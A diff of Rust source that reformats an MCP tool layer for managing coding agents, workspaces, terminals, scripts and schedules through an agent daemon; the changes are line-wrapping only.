-        out.push_str(&format!("… and {} more (narrow with lead, kind, state or q).\n", rows.len() - 120));
+        out.push_str(&format!(
+            "… and {} more (narrow with lead, kind, state or q).\n",
+            rows.len() - 120
+        ));
     }
     if v["readOnly"] == Value::Bool(true) {
         out.push_str("The ledger is read-only right now.\n");
@@ -1590,14 +1859,24 @@ fn id_text(v: &Value) -> String {
     let view = v.get("view").cloned().unwrap_or_else(|| v.clone());
     let mut out = id_line(&view).trim_start_matches("- ").to_owned();
     out.push('\n');
-    for (k, label) in [("spec", "spec"), ("where", "where"), ("base", "base"), ("result", "result"), ("workspace", "workspace"), ("repo", "repo")] {
+    for (k, label) in [
+        ("spec", "spec"),
+        ("where", "where"),
+        ("base", "base"),
+        ("result", "result"),
+        ("workspace", "workspace"),
+        ("repo", "repo"),
+    ] {
         let s = view.get(k).and_then(Value::as_str).unwrap_or("");
         if !s.is_empty() {
             out.push_str(&format!("  {label}: {}\n", oneline(s, 600)));
         }
     }
     if let Some(n) = v["rows"].as_array().map(Vec::len) {
-        out.push_str(&format!("  {} row(s) in its history (id_trace shows the chain).\n", n));
+        out.push_str(&format!(
+            "  {} row(s) in its history (id_trace shows the chain).\n",
+            n
+        ));
     }
     out
 }
@@ -1610,7 +1889,11 @@ fn trace_text(v: &Value) -> String {
         out.push_str("Nothing links to it.\n");
     }
     for l in links.iter().take(60) {
-        out.push_str(&format!("  {} → {}\n", str_of(l, "relation"), id_line(&l["view"]).trim_start_matches("- ")));
+        out.push_str(&format!(
+            "  {} → {}\n",
+            str_of(l, "relation"),
+            id_line(&l["view"]).trim_start_matches("- ")
+        ));
     }
     if links.len() > 60 {
         out.push_str(&format!("  … and {} more.\n", links.len() - 60));
@@ -1662,7 +1945,10 @@ fn work_list_text(v: &Value) -> String {
         out.push('\n');
     }
     if jobs.len() > 60 {
-        out.push_str(&format!("… and {} more (narrow with lead).\n", jobs.len() - 60));
+        out.push_str(&format!(
+            "… and {} more (narrow with lead).\n",
+            jobs.len() - 60
+        ));
     }
     out
 }
@@ -1698,7 +1984,10 @@ fn work_text(j: &Value) -> String {
         detail.push(format!("{n} file(s) changed"));
     }
     if let Some(head) = j["afterHead"].as_str().filter(|h| !h.is_empty()) {
-        detail.push(format!("head {}", head.chars().take(10).collect::<String>()));
+        detail.push(format!(
+            "head {}",
+            head.chars().take(10).collect::<String>()
+        ));
     }
     out.push_str(&detail.join(" · "));
     out.push('\n');
@@ -1713,7 +2002,10 @@ fn work_text(j: &Value) -> String {
             "  attempt: {} · {}{}\n",
             str_of(a, "lane"),
             str_of(a, "outcome"),
-            a["reason"].as_str().map(|r| format!(" · {}", oneline(r, 200))).unwrap_or_default()
+            a["reason"]
+                .as_str()
+                .map(|r| format!(" · {}", oneline(r, 200)))
+                .unwrap_or_default()
         ));
     }
     if let Some(n) = j["note"].as_str().filter(|n| !n.is_empty()) {
@@ -1727,7 +2019,10 @@ fn board_text(v: &Value) -> String {
     let rows = |k: &str| v[k].as_array().cloned().unwrap_or_default();
     let mut out = String::new();
     let workspaces = rows("workspaces");
-    let open: Vec<&Value> = workspaces.iter().filter(|w| w["state"] != "merged").collect();
+    let open: Vec<&Value> = workspaces
+        .iter()
+        .filter(|w| w["state"] != "merged")
+        .collect();
     out.push_str(&format!(
         "{} worktree(s) open of {} on the board.\n",
         open.len(),
@@ -1749,7 +2044,10 @@ fn board_text(v: &Value) -> String {
             }
         ));
         if let Some(t) = w["task"].as_object() {
-            out.push_str(&format!("    task: {}\n", oneline(t["title"].as_str().unwrap_or(""), 160)));
+            out.push_str(&format!(
+                "    task: {}\n",
+                oneline(t["title"].as_str().unwrap_or(""), 160)
+            ));
         }
     }
     if open.len() > 30 {
@@ -1758,7 +2056,12 @@ fn board_text(v: &Value) -> String {
     let queue = rows("queue");
     out.push_str(&format!("Merge/deploy queue: {} job(s).\n", queue.len()));
     for j in queue.iter().take(15) {
-        out.push_str(&format!("  - {} · {} · {}\n", str_of(j, "jobId"), str_of(j, "kind"), str_of(j, "state")));
+        out.push_str(&format!(
+            "  - {} · {} · {}\n",
+            str_of(j, "jobId"),
+            str_of(j, "kind"),
+            str_of(j, "state")
+        ));
     }
     let recent = rows("recentJobs");
     if !recent.is_empty() {
@@ -1777,7 +2080,10 @@ fn board_text(v: &Value) -> String {
     }
     let unmanaged = rows("unmanaged");
     if !unmanaged.is_empty() {
-        out.push_str(&format!("{} worktree(s) agentd does not manage.\n", unmanaged.len()));
+        out.push_str(&format!(
+            "{} worktree(s) agentd does not manage.\n",
+            unmanaged.len()
+        ));
     }
     let hosts = rows("hosts");
     if !hosts.is_empty() {
@@ -1799,7 +2105,10 @@ impl Tools<'_> {
         if let Ok(v) = HeaderValue::from_str(&format!("{}:{}", c.id, c.name)) {
             h.insert("x-lucina-mcp-caller", v);
         }
-        h.insert("x-lucina-delegation-depth", HeaderValue::from(u16::from(c.depth)));
+        h.insert(
+            "x-lucina-delegation-depth",
+            HeaderValue::from(u16::from(c.depth)),
+        );
         if let Ok(v) = HeaderValue::from_str(&format!("mcp:{}", c.name)) {
             h.insert("x-secretary-caller", v);
         }
@@ -1816,49 +2125,81 @@ impl Tools<'_> {
     ) -> Result<Value, BackendError> {
         self.app
             .backend
-            .send_agents(method, &format!("/v1/agents{path}"), query, body, timeout, self.agents_headers())
+            .send_agents(
+                method,
+                &format!("/v1/agents{path}"),
+                query,
+                body,
+                timeout,
+                self.agents_headers(),
+            )
             .await
     }
 
     /// The permission mode for an MCP run of `provider` (from `/providers`, see [`pick_mode`]).
-    async fn safe_mode(&self, provider: &str, mode: Option<&str>) -> Result<Option<String>, ToolError> {
+    async fn safe_mode(
+        &self,
+        provider: &str,
+        mode: Option<&str>,
+    ) -> Result<Option<String>, ToolError> {
         let providers = self.aget("/providers", &[]).await?;
-        let info = providers.as_array().into_iter().flatten().find(|p| p["id"] == provider).ok_or_else(|| {
-            let ids: Vec<&str> = providers
-                .as_array()
-                .into_iter()
-                .flatten()
-                .filter_map(|p| p["id"].as_str())
-                .filter(|id| !UNSUPERVISED.contains(id))
-                .collect();
-            bad(format!("No provider {provider:?}. Available: {}.", ids.join(", ")))
-        })?;
+        let info = providers
+            .as_array()
+            .into_iter()
+            .flatten()
+            .find(|p| p["id"] == provider)
+            .ok_or_else(|| {
+                let ids: Vec<&str> = providers
+                    .as_array()
+                    .into_iter()
+                    .flatten()
+                    .filter_map(|p| p["id"].as_str())
+                    .filter(|id| !UNSUPERVISED.contains(id))
+                    .collect();
+                bad(format!(
+                    "No provider {provider:?}. Available: {}.",
+                    ids.join(", ")
+                ))
+            })?;
         pick_mode(info, mode)
     }
 
     async fn aget(&self, path: &str, query: &[(&str, String)]) -> Result<Value, ToolError> {
-        self.areq(Method::GET, path, query, None, CALL_TIMEOUT).await.map_err(refusal)
+        self.areq(Method::GET, path, query, None, CALL_TIMEOUT)
+            .await
+            .map_err(refusal)
     }
 
     async fn apost(&self, path: &str, body: &Value) -> Result<Value, ToolError> {
-        self.areq(Method::POST, path, &[], Some(body), CALL_TIMEOUT).await.map_err(refusal)
+        self.areq(Method::POST, path, &[], Some(body), CALL_TIMEOUT)
+            .await
+            .map_err(refusal)
     }
 
     /// The daemon's capability report: `GET /capabilities`, or `GET /providers`
     /// wrapped the same way when the daemon is older and has no such route.
     async fn capabilities(&self) -> Result<Value, ToolError> {
-        match self.areq(Method::GET, "/capabilities", &[], None, CALL_TIMEOUT).await {
+        match self
+            .areq(Method::GET, "/capabilities", &[], None, CALL_TIMEOUT)
+            .await
+        {
             Ok(v) if v.is_object() => Ok(v),
             Ok(v) => Ok(json!({"providers": v})),
-            Err(e) if route_missing(&e, "") => {
-                self.aget("/providers", &[]).await.map(|p| json!({"providers": p}))
-            }
+            Err(e) if route_missing(&e, "") => self
+                .aget("/providers", &[])
+                .await
+                .map(|p| json!({"providers": p})),
             Err(e) => Err(refusal(e)),
         }
     }
 
     /// Waits up to `secs` in slices, reporting progress between them.
-    async fn wait_agent(&self, id: &str, secs: u64, tick: &mut (dyn FnMut(u64) + Send)) -> Result<Value, ToolError> {
+    async fn wait_agent(
+        &self,
+        id: &str,
+        secs: u64,
+        tick: &mut (dyn FnMut(u64) + Send),
+    ) -> Result<Value, ToolError> {
         let started = Instant::now();
         loop {
             let left = secs.saturating_sub(started.elapsed().as_secs());
@@ -1895,13 +2236,22 @@ impl Tools<'_> {
     }
 
     async fn items(&self, archived: bool) -> Result<Vec<Value>, ToolError> {
-        let q: &[(&str, String)] = if archived { &[("archived", "true".into())] } else { &[] };
+        let q: &[(&str, String)] = if archived {
+            &[("archived", "true".into())]
+        } else {
+            &[]
+        };
         let v = self.aget("/items", q).await?;
         Ok(v["agents"].as_array().cloned().unwrap_or_default())
     }
 
     /// Every agents-scope tool. `tick` reports progress while waiting.
-    pub async fn agents(&self, name: &str, args: &JsonObject, tick: &mut (dyn FnMut(u64) + Send)) -> Result<Outcome, ToolError> {
+    pub async fn agents(
+        &self,
+        name: &str,
+        args: &JsonObject,
+        tick: &mut (dyn FnMut(u64) + Send),
+    ) -> Result<Outcome, ToolError> {
         let c = self.caller;
         match name {
             "agents_list" => {
@@ -1925,7 +2275,10 @@ impl Tools<'_> {
                     out.push('\n');
                 }
                 if total > items.len() {
-                    out.push_str(&format!("… and {} more (raise limit).\n", total - items.len()));
+                    out.push_str(&format!(
+                        "… and {} more (raise limit).\n",
+                        total - items.len()
+                    ));
                 }
                 Ok(Outcome::text(clip(&out)))
             }
@@ -1934,8 +2287,15 @@ impl Tools<'_> {
                 let q = text("q", &a.q, 200)?.to_lowercase();
                 let limit = a.limit.unwrap_or(20).clamp(1, 100);
                 // agentd's search (phase 6): names with typos, plus what was said.
-                let query = [("q", q.clone()), ("limit", limit.to_string()), ("archived", a.archived.unwrap_or(true).to_string())];
-                match self.areq(Method::GET, "/search", &query, None, CALL_TIMEOUT).await {
+                let query = [
+                    ("q", q.clone()),
+                    ("limit", limit.to_string()),
+                    ("archived", a.archived.unwrap_or(true).to_string()),
+                ];
+                match self
+                    .areq(Method::GET, "/search", &query, None, CALL_TIMEOUT)
+                    .await
+                {
                     Ok(v) => {
                         let results = v["results"].as_array().cloned().unwrap_or_default();
                         if results.is_empty() {
@@ -1951,7 +2311,11 @@ impl Tools<'_> {
                                 str_of(r, "status")
                             ));
                             for m in r["matches"].as_array().into_iter().flatten().take(3) {
-                                out.push_str(&format!("    {}: {}\n", str_of(m, "field"), str_of(m, "snippet").replace('\n', " ")));
+                                out.push_str(&format!(
+                                    "    {}: {}\n",
+                                    str_of(m, "field"),
+                                    str_of(m, "snippet").replace('\n', " ")
+                                ));
                             }
                         }
                         return Ok(Outcome::text(clip(&out)));
@@ -1974,7 +2338,15 @@ impl Tools<'_> {
                     ]
                     .join(" ")
                         + " "
-                        + &v["labels"].as_object().map(|l| l.values().filter_map(Value::as_str).collect::<Vec<_>>().join(" ")).unwrap_or_default();
+                        + &v["labels"]
+                            .as_object()
+                            .map(|l| {
+                                l.values()
+                                    .filter_map(Value::as_str)
+                                    .collect::<Vec<_>>()
+                                    .join(" ")
+                            })
+                            .unwrap_or_default();
                     let hay = hay.to_lowercase();
                     words.iter().all(|w| hay.contains(w))
                 });
@@ -2004,7 +2376,9 @@ impl Tools<'_> {
                 }
                 let mode = a.mode.as_deref().map(str::trim).filter(|m| !m.is_empty());
                 if mode.is_some_and(|m| !word(m, 40, b"_-")) {
-                    return Err(bad("`mode` is a permission mode id such as plan, default or acceptEdits"));
+                    return Err(bad(
+                        "`mode` is a permission mode id such as plan, default or acceptEdits",
+                    ));
                 }
                 let browser = a.browser == Some(true);
                 let retries = a.max_retries.unwrap_or(0);
@@ -2113,22 +2487,36 @@ impl Tools<'_> {
                     out.push(' ');
                     out.push_str(&wait_text(&w, secs));
                 } else {
-                    out.push_str(&format!(" Call agent_wait with agent_id \"{id}\" for its answer."));
+                    out.push_str(&format!(
+                        " Call agent_wait with agent_id \"{id}\" for its answer."
+                    ));
                 }
-                Ok(Outcome { text: out, target: Some(id) })
+                Ok(Outcome {
+                    text: out,
+                    target: Some(id),
+                })
             }
             "agent_send" => {
                 let a: SendArgs = parse(args)?;
                 let id = agent_ref(&a.agent_id)?;
                 let prompt = text("prompt", &a.prompt, MAX_PROMPT_CHARS)?;
-                let behavior = if a.steer == Some(true) { "steer" } else { "interrupt" };
+                let behavior = if a.steer == Some(true) {
+                    "steer"
+                } else {
+                    "interrupt"
+                };
                 let v = self
-                    .apost(&format!("/{}/send", seg(id)), &json!({"prompt": prompt, "activeTurnBehavior": behavior}))
+                    .apost(
+                        &format!("/{}/send", seg(id)),
+                        &json!({"prompt": prompt, "activeTurnBehavior": behavior}),
+                    )
                     .await?;
                 let full = v["agentId"].as_str().unwrap_or(id).to_owned();
                 let mut out = match v["disposition"].as_str() {
                     Some("steered") => "Added to its running turn.".to_owned(),
-                    Some("out_of_band") => "Handled as a command, outside the conversation.".to_owned(),
+                    Some("out_of_band") => {
+                        "Handled as a command, outside the conversation.".to_owned()
+                    }
                     _ => "Sent; it started a new turn.".to_owned(),
                 };
                 let secs = wait_secs(a.wait_seconds, 0);
@@ -2137,7 +2525,10 @@ impl Tools<'_> {
                     out.push(' ');
                     out.push_str(&wait_text(&w, secs));
                 }
-                Ok(Outcome { text: out, target: Some(full) })
+                Ok(Outcome {
+                    text: out,
+                    target: Some(full),
+                })
             }
             "agent_wait" => {
                 let a: WaitArgs = parse(args)?;
@@ -2150,7 +2541,13 @@ impl Tools<'_> {
                 let a: LogsArgs = parse(args)?;
                 let id = agent_ref(&a.agent_id)?;
                 let v = self
-                    .areq(Method::GET, &format!("/{}/timeline", seg(id)), &[], None, Duration::from_secs(60))
+                    .areq(
+                        Method::GET,
+                        &format!("/{}/timeline", seg(id)),
+                        &[],
+                        None,
+                        Duration::from_secs(60),
+                    )
                     .await
                     .map_err(refusal)?;
                 Ok(Outcome::text(logs_text(&v, a.tail.unwrap_or(40) as usize)?))
@@ -2164,19 +2561,26 @@ impl Tools<'_> {
             "agent_stop" => {
                 let a: AgentArgs = parse(args)?;
                 let id = agent_ref(&a.agent_id)?;
-                let v = self.apost(&format!("/{}/stop", seg(id)), &json!({})).await?;
+                let v = self
+                    .apost(&format!("/{}/stop", seg(id)), &json!({}))
+                    .await?;
                 let full = v["agentId"].as_str().unwrap_or(id).to_owned();
                 let text = if v["stopped"] == true {
                     format!("Stopped agent {full}. Its work so far stays in its workspace.")
                 } else {
                     format!("Agent {full} was not running.")
                 };
-                Ok(Outcome { text, target: Some(full) })
+                Ok(Outcome {
+                    text,
+                    target: Some(full),
+                })
             }
             "agent_archive" => {
                 let a: AgentArgs = parse(args)?;
                 let id = agent_ref(&a.agent_id)?;
-                let v = self.apost(&format!("/{}/archive", seg(id)), &json!({})).await?;
+                let v = self
+                    .apost(&format!("/{}/archive", seg(id)), &json!({}))
+                    .await?;
                 let full = v["agentId"].as_str().unwrap_or(id).to_owned();
                 Ok(Outcome {
                     text: format!(
@@ -2194,9 +2598,15 @@ impl Tools<'_> {
                     query.push(("existing", "true".to_owned()));
                 }
                 let v = self.aget("/workspaces", &query).await?;
-                let q = a.q.as_deref().map(|q| q.trim().to_lowercase()).filter(|q| !q.is_empty());
+                let q =
+                    a.q.as_deref()
+                        .map(|q| q.trim().to_lowercase())
+                        .filter(|q| !q.is_empty());
                 let all: Vec<&Value> = v["workspaces"].as_array().into_iter().flatten().collect();
-                let gone = all.iter().filter(|w| w["cwdExists"].as_bool() == Some(false)).count();
+                let gone = all
+                    .iter()
+                    .filter(|w| w["cwdExists"].as_bool() == Some(false))
+                    .count();
                 // An older daemon ignores `?existing=true`, so the gone directories are
                 // filtered here too.
                 let list: Vec<&Value> = all
@@ -2259,8 +2669,13 @@ impl Tools<'_> {
                 if let Some(r) = v["setupSkippedReason"].as_str() {
                     out.push_str(&format!("Setup scripts did not run: {r}\n"));
                 }
-                out.push_str(&format!("Start an agent in it with agent_run and workspace_id \"{id}\"."));
-                Ok(Outcome { text: out, target: Some(id) })
+                out.push_str(&format!(
+                    "Start an agent in it with agent_run and workspace_id \"{id}\"."
+                ));
+                Ok(Outcome {
+                    text: out,
+                    target: Some(id),
+                })
             }
             "project_create" => {
                 let a: ProjectCreateArgs = parse(args)?;
@@ -2268,17 +2683,33 @@ impl Tools<'_> {
                 let name = text("name", &a.name, 80)?;
                 let group = project_group(a.group.as_deref())?;
                 let description = opt_text("description", a.description.as_deref(), 4000)?;
-                let branch = match a.workspace_branch.as_deref().map(str::trim).filter(|b| !b.is_empty()) {
-                    Some(b) if !word(b, 60, b"-") || b.bytes().any(|ch| ch.is_ascii_uppercase()) => {
+                let branch = match a
+                    .workspace_branch
+                    .as_deref()
+                    .map(str::trim)
+                    .filter(|b| !b.is_empty())
+                {
+                    Some(b)
+                        if !word(b, 60, b"-") || b.bytes().any(|ch| ch.is_ascii_uppercase()) =>
+                    {
                         return Err(bad("`workspace_branch` is a-z, 0-9 and '-', up to 60"));
                     }
                     Some(b) => b.to_owned(),
                     None => "work-initial".to_owned(),
                 };
-                let if_exists = match a.if_exists.as_deref().map(str::trim).filter(|s| !s.is_empty()) {
+                let if_exists = match a
+                    .if_exists
+                    .as_deref()
+                    .map(str::trim)
+                    .filter(|s| !s.is_empty())
+                {
                     None | Some("error") => "error",
                     Some("reuse") => "reuse",
-                    Some(other) => return Err(bad(format!("`if_exists` is \"error\" or \"reuse\", not {other:?}"))),
+                    Some(other) => {
+                        return Err(bad(format!(
+                            "`if_exists` is \"error\" or \"reuse\", not {other:?}"
+                        )))
+                    }
                 };
                 let mut body = json!({
                     "name": name,
@@ -2302,20 +2733,36 @@ impl Tools<'_> {
                 let id = workspace_ref(&a.workspace_id)?;
                 let mode = a.mode.unwrap_or(DiffMode::All).as_str();
                 let only = a.path.as_deref().map(rel_path).transpose()?;
-                let v = self.aget(&format!("/workspaces/{}/diff", seg(id)), &[("mode", mode.to_owned())]).await?;
+                let v = self
+                    .aget(
+                        &format!("/workspaces/{}/diff", seg(id)),
+                        &[("mode", mode.to_owned())],
+                    )
+                    .await?;
                 Ok(Outcome::text(diff_text(&v, mode, only.as_deref())))
             }
             "files_list" => {
                 let a: FilesArgs = parse(args)?;
                 let id = workspace_ref(&a.workspace_id)?;
-                let path = a.path.as_deref().map(rel_path).transpose()?.unwrap_or_default();
-                let v = self.aget(&format!("/workspaces/{}/files", seg(id)), &[("path", path)]).await?;
+                let path = a
+                    .path
+                    .as_deref()
+                    .map(rel_path)
+                    .transpose()?
+                    .unwrap_or_default();
+                let v = self
+                    .aget(&format!("/workspaces/{}/files", seg(id)), &[("path", path)])
+                    .await?;
                 let mut out = format!("{}/\n", str_of(&v, "path"));
                 for e in v["entries"].as_array().into_iter().flatten() {
                     if e["kind"] == "directory" {
                         out.push_str(&format!("- {}/\n", str_of(e, "name")));
                     } else {
-                        out.push_str(&format!("- {} ({} B)\n", str_of(e, "name"), e["size"].as_u64().unwrap_or(0)));
+                        out.push_str(&format!(
+                            "- {} ({} B)\n",
+                            str_of(e, "name"),
+                            e["size"].as_u64().unwrap_or(0)
+                        ));
                     }
                 }
                 Ok(Outcome::text(clip(&out)))
@@ -2328,7 +2775,10 @@ impl Tools<'_> {
                     return Err(bad("`path` names a file"));
                 }
                 let v = self
-                    .aget(&format!("/workspaces/{}/file", seg(id)), &[("path", path.clone()), ("maxBytes", "2000000".into())])
+                    .aget(
+                        &format!("/workspaces/{}/file", seg(id)),
+                        &[("path", path.clone()), ("maxBytes", "2000000".into())],
+                    )
                     .await?;
                 if v["kind"] != "text" {
                     return Ok(Outcome::text(format!(
@@ -2350,7 +2800,11 @@ impl Tools<'_> {
             }
             "permissions_list" => {
                 let a: PermissionsArgs = parse(args)?;
-                let q: &[(&str, String)] = if a.all == Some(true) { &[("all", "true".into())] } else { &[] };
+                let q: &[(&str, String)] = if a.all == Some(true) {
+                    &[("all", "true".into())]
+                } else {
+                    &[]
+                };
                 let v = self.aget("/permissions", q).await?;
                 let list = v["permissions"].as_array().cloned().unwrap_or_default();
                 let mut out = if list.is_empty() {
@@ -2383,13 +2837,24 @@ impl Tools<'_> {
                 out.push_str(&availability_text(&caps));
                 out.push_str(&limits_text(&caps, &self.app.cfg));
                 // The queue's depth, from agentd's own list (left out when it has none).
-                if let Ok(w) = self.areq(Method::GET, "/work", &[], None, CALL_TIMEOUT).await {
+                if let Ok(w) = self
+                    .areq(Method::GET, "/work", &[], None, CALL_TIMEOUT)
+                    .await
+                {
                     out.push_str(&queue_text(&w));
                 }
                 // Schedules, from agentd's `/usage` (phase 6; left out on an older daemon).
-                if let Ok(u) = self.areq(Method::GET, "/usage", &[], None, CALL_TIMEOUT).await {
+                if let Ok(u) = self
+                    .areq(Method::GET, "/usage", &[], None, CALL_TIMEOUT)
+                    .await
+                {
                     let n = |k: &str| u["schedules"][k].as_u64().unwrap_or(0);
-                    out.push_str(&format!("Schedules: {} active, {} paused, {} completed.\n", n("active"), n("paused"), n("completed")));
+                    out.push_str(&format!(
+                        "Schedules: {} active, {} paused, {} completed.\n",
+                        n("active"),
+                        n("paused"),
+                        n("completed")
+                    ));
                 }
                 Ok(Outcome::text(out))
             }
@@ -2399,7 +2864,10 @@ impl Tools<'_> {
                     Some(w) => vec![("workspaceId", workspace_ref(w)?.to_owned())],
                     None => Vec::new(),
                 };
-                let v = self.areq(Method::GET, "/terminals", &q, None, CALL_TIMEOUT).await.map_err(|e| no_terminals(e, &[]))?;
+                let v = self
+                    .areq(Method::GET, "/terminals", &q, None, CALL_TIMEOUT)
+                    .await
+                    .map_err(|e| no_terminals(e, &[]))?;
                 let list = v["terminals"].as_array().cloned().unwrap_or_default();
                 if list.is_empty() {
                     return Ok(Outcome::text(
@@ -2418,15 +2886,33 @@ impl Tools<'_> {
                 let id = terminal_ref(&a.terminal_id)?;
                 let n = a.lines.unwrap_or(200).clamp(1, 2000);
                 let v = self
-                    .areq(Method::GET, &format!("/terminals/{}/capture", seg(id)), &[("start", format!("-{n}"))], None, CALL_TIMEOUT)
+                    .areq(
+                        Method::GET,
+                        &format!("/terminals/{}/capture", seg(id)),
+                        &[("start", format!("-{n}"))],
+                        None,
+                        CALL_TIMEOUT,
+                    )
                     .await
                     .map_err(|e| no_terminals(e, &["TERMINAL_NOT_FOUND"]))?;
-                let mut lines: Vec<&str> = v["lines"].as_array().into_iter().flatten().filter_map(Value::as_str).collect();
+                let mut lines: Vec<&str> = v["lines"]
+                    .as_array()
+                    .into_iter()
+                    .flatten()
+                    .filter_map(Value::as_str)
+                    .collect();
                 while lines.last().is_some_and(|l| l.is_empty()) {
                     lines.pop();
                 }
                 let body = clip_tail(&lines.join("\n"), MAX_TEXT);
-                Ok(Outcome { text: format!("Terminal {id}, last {} line(s) of {}:\n{body}", lines.len(), v["totalLines"].as_u64().unwrap_or(0)), target: Some(id.to_owned()) })
+                Ok(Outcome {
+                    text: format!(
+                        "Terminal {id}, last {} line(s) of {}:\n{body}",
+                        lines.len(),
+                        v["totalLines"].as_u64().unwrap_or(0)
+                    ),
+                    target: Some(id.to_owned()),
+                })
             }
             "terminal_send" => {
                 let a: TerminalSendArgs = parse(args)?;
@@ -2436,7 +2922,13 @@ impl Tools<'_> {
                 }
                 let body = json!({"keys": a.keys, "literal": a.literal.unwrap_or(false)});
                 let v = self
-                    .areq(Method::POST, &format!("/terminals/{}/input", seg(id)), &[], Some(&body), CALL_TIMEOUT)
+                    .areq(
+                        Method::POST,
+                        &format!("/terminals/{}/input", seg(id)),
+                        &[],
+                        Some(&body),
+                        CALL_TIMEOUT,
+                    )
                     .await
                     .map_err(|e| no_terminals(e, &["TERMINAL_NOT_FOUND", "TERMINAL_EXITED"]))?;
                 Ok(Outcome {
@@ -2446,9 +2938,19 @@ impl Tools<'_> {
             }
             "scripts_list" => {
                 let a: WorkspaceArgs = parse(args)?;
-                let id = workspace_ref(a.workspace_id.as_deref().ok_or_else(|| bad("`workspace_id` is required"))?)?;
+                let id = workspace_ref(
+                    a.workspace_id
+                        .as_deref()
+                        .ok_or_else(|| bad("`workspace_id` is required"))?,
+                )?;
                 let v = self
-                    .areq(Method::GET, &format!("/workspaces/{}/scripts", seg(id)), &[], None, CALL_TIMEOUT)
+                    .areq(
+                        Method::GET,
+                        &format!("/workspaces/{}/scripts", seg(id)),
+                        &[],
+                        None,
+                        CALL_TIMEOUT,
+                    )
                     .await
                     .map_err(|e| no_terminals(e, &["WORKSPACE_NOT_FOUND"]))?;
                 let list = v["scripts"].as_array().cloned().unwrap_or_default();
@@ -2461,24 +2963,49 @@ impl Tools<'_> {
                     out.push('\n');
                 }
                 out.push_str("Services are opened by the owner in the Secretary app; their output is in terminal_read.");
-                Ok(Outcome { text: clip(&out), target: Some(id.to_owned()) })
+                Ok(Outcome {
+                    text: clip(&out),
+                    target: Some(id.to_owned()),
+                })
             }
             "script_start" | "script_stop" => {
                 let a: ScriptArgs = parse(args)?;
                 let id = workspace_ref(&a.workspace_id)?;
                 let script = script_ref(&a.script)?;
-                let verb = if name == "script_start" { "start" } else { "stop" };
+                let verb = if name == "script_start" {
+                    "start"
+                } else {
+                    "stop"
+                };
                 let v = self
-                    .areq(Method::POST, &format!("/workspaces/{}/scripts/{}/{verb}", seg(id), seg(script)), &[], Some(&json!({})), CALL_TIMEOUT)
+                    .areq(
+                        Method::POST,
+                        &format!("/workspaces/{}/scripts/{}/{verb}", seg(id), seg(script)),
+                        &[],
+                        Some(&json!({})),
+                        CALL_TIMEOUT,
+                    )
                     .await
                     .map_err(|e| no_terminals(e, &["WORKSPACE_NOT_FOUND"]))?;
-                let what = if verb == "start" { "Started" } else { "Stopped" };
-                Ok(Outcome { text: format!("{what} {script} in {id}:\n{}", script_line(&v)), target: Some(format!("{id}/{script}")) })
+                let what = if verb == "start" {
+                    "Started"
+                } else {
+                    "Stopped"
+                };
+                Ok(Outcome {
+                    text: format!("{what} {script} in {id}:\n{}", script_line(&v)),
+                    target: Some(format!("{id}/{script}")),
+                })
             }
             "schedules_list" => {
                 let _: NoArgs = parse(args)?;
-                let v = match self.areq(Method::GET, "/schedules", &[], None, CALL_TIMEOUT).await {
-                    Err(e) if route_missing(&e, "SCHEDULE_NOT_FOUND") => return Err(bad(PHASE6_SCHEDULES)),
+                let v = match self
+                    .areq(Method::GET, "/schedules", &[], None, CALL_TIMEOUT)
+                    .await
+                {
+                    Err(e) if route_missing(&e, "SCHEDULE_NOT_FOUND") => {
+                        return Err(bad(PHASE6_SCHEDULES))
+                    }
                     r => r.map_err(refusal)?,
                 };
                 let list = v["schedules"].as_array().cloned().unwrap_or_default();
@@ -2510,13 +3037,27 @@ impl Tools<'_> {
                 if let Some(t) = opt_text("title", a.title.as_deref(), 120)? {
                     body["title"] = json!(t);
                 }
-                let v = match self.areq(Method::POST, "/schedules", &[], Some(&body), CALL_TIMEOUT).await {
-                    Err(e) if route_missing(&e, "SCHEDULE_NOT_FOUND") => return Err(bad(PHASE6_SCHEDULES)),
+                let v = match self
+                    .areq(Method::POST, "/schedules", &[], Some(&body), CALL_TIMEOUT)
+                    .await
+                {
+                    Err(e) if route_missing(&e, "SCHEDULE_NOT_FOUND") => {
+                        return Err(bad(PHASE6_SCHEDULES))
+                    }
                     r => r.map_err(refusal)?,
                 };
                 let id = str_of(&v, "id").to_owned();
-                let next = v["nextRunAt"].as_str().map(|n| format!(", next run {n}")).unwrap_or_default();
-                Ok(Outcome { text: format!("Added schedule {id} ({}{next}).", cadence_text(&v).unwrap_or_else(|| cron.to_owned())), target: Some(id) })
+                let next = v["nextRunAt"]
+                    .as_str()
+                    .map(|n| format!(", next run {n}"))
+                    .unwrap_or_default();
+                Ok(Outcome {
+                    text: format!(
+                        "Added schedule {id} ({}{next}).",
+                        cadence_text(&v).unwrap_or_else(|| cron.to_owned())
+                    ),
+                    target: Some(id),
+                })
             }
             "schedule_remove" => {
                 let a: ScheduleArgs = parse(args)?;
@@ -2526,7 +3067,9 @@ impl Tools<'_> {
                 }
                 let path = format!("/schedules/{}", seg(id));
                 let s = match self.areq(Method::GET, &path, &[], None, CALL_TIMEOUT).await {
-                    Err(e) if route_missing(&e, "SCHEDULE_NOT_FOUND") => return Err(bad(PHASE6_SCHEDULES)),
+                    Err(e) if route_missing(&e, "SCHEDULE_NOT_FOUND") => {
+                        return Err(bad(PHASE6_SCHEDULES))
+                    }
                     r => r.map_err(refusal)?,
                 };
                 if !may_change_schedule(c, &s) {
@@ -2534,22 +3077,38 @@ impl Tools<'_> {
                         "That schedule was not created by this connection, so it can't change it. The owner can, in the Secretary app.",
                     ));
                 }
-                self.areq(Method::DELETE, &path, &[], None, CALL_TIMEOUT).await.map_err(refusal)?;
-                Ok(Outcome { text: format!("Removed schedule {id}."), target: Some(id.to_owned()) })
+                self.areq(Method::DELETE, &path, &[], None, CALL_TIMEOUT)
+                    .await
+                    .map_err(refusal)?;
+                Ok(Outcome {
+                    text: format!("Removed schedule {id}."),
+                    target: Some(id.to_owned()),
+                })
             }
             "catalog_get" => {
                 let a: CatalogGetArgs = parse(args)?;
                 let id = catalog_id(&a.id)?;
-                let c = self.aget(&format!("/catalog/components/{}", seg(id)), &[]).await?;
-                Ok(Outcome { text: clip(&component_text(&c)), target: Some(id.to_owned()) })
+                let c = self
+                    .aget(&format!("/catalog/components/{}", seg(id)), &[])
+                    .await?;
+                Ok(Outcome {
+                    text: clip(&component_text(&c)),
+                    target: Some(id.to_owned()),
+                })
             }
             "catalog_impact" => {
                 let a: CatalogImpactArgs = parse(args)?;
                 if a.ids.is_empty() || a.ids.len() > 20 {
                     return Err(bad("`ids` takes 1-20 component ids"));
                 }
-                let ids = a.ids.iter().map(|i| catalog_id(i)).collect::<Result<Vec<_>, _>>()?;
